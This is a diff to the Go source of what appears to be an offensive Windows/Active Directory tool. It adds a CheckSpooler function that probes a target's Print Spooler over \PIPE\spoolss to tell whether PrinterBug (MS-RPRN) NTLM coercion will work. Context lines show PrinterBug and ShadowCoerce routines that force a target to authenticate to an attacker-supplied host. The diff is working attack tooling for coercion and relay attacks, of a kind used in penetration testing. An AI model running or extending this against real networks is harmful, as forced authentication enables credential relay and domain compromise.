@@ -141,6 +141,32 @@ func PrinterBug(session *gofenrirsmb.Session, attackerIP string) (*CoerceResult,
 	return &CoerceResult{Pipe: spoolss.PipeName, Status: errStr}, callErr
 }
 
+// CheckSpooler reports whether the Print Spooler is reachable on the target: a
+// successful RpcOpenPrinter over \PIPE\spoolss, which means MS-RPRN (PrinterBug)
+// coercion is likely possible. It opens a handle only and subscribes nothing, so
+// it triggers no callback. A refused bind or open means the spooler is down.
+func CheckSpooler(session *gofenrirsmb.Session) (bool, error) {
+	if err := session.TreeConnect("IPC$"); err != nil {
+		return false, fmt.Errorf("IPC$: %w", err)
+	}
+	transport, err := session.Client.RPCTransport(spoolss.PipeName)
+	if err != nil {
+		return false, fmt.Errorf("open %s: %w", spoolss.PipeName, err)
+	}
+	rpc := dcerpcclient.NewClient(transport)
+	if err := rpc.Bind(spoolss.SyntaxID()); err != nil {
+		rpc.Close()
+		return false, nil // bind refused: spooler not reachable
+	}
+	defer rpc.Close()
+	const maximumAllowed = ndr.DWORD(0x02000000)
+	printerName := ndr.WSTR(`\\` + session.Host)
+	if _, err := spoolssfunctions.RpcOpenPrinter(rpc, &printerName, nil, msrprn.DEVMODE_CONTAINER{}, maximumAllowed); err != nil {
+		return false, nil // spooler down
+	}
+	return true, nil
+}
+
 // ShadowCoerce triggers NTLM coercion via MS-FSRVP (the File Server VSS Agent,
 // "ShadowCoerce"). It calls IsPathShadowCopied with a UNC path on \\attackerIP,
 // making the target authenticate back. Requires the File Server VSS Agent Service.
